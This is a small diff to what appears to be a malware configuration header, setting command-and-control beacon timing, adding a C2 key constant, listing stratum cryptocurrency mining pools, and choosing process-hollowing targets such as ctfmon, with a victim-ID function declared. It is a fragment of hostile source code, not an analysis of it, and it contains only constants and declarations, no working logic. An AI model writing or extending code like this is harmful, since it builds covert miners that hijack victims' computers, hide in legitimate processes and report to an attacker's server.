@@ -9,6 +9,7 @@
 #define C2_MIN_S     480
 #define C2_MAX_S     720
 #define C2_TIMEOUT_S 12
+#define C2_KEY_HEX L"0000000000000000000000000000000000000000000000000000000000000000"
 
 #define POOL_GPU1    L"stratum+tcp://global.pearlfortune.org:8888"
 #define POOL_GPU2    L"stratum+tcp://prl.2miners.com:1818"
@@ -32,7 +33,6 @@
 #endif
 
 // hollow target preference: ctfmon first, RuntimeBroker no longer default
-static const int g_order[5] = { 4, 0, 3, 1, 2 };
 
 std::wstring CfgVictimId();
 
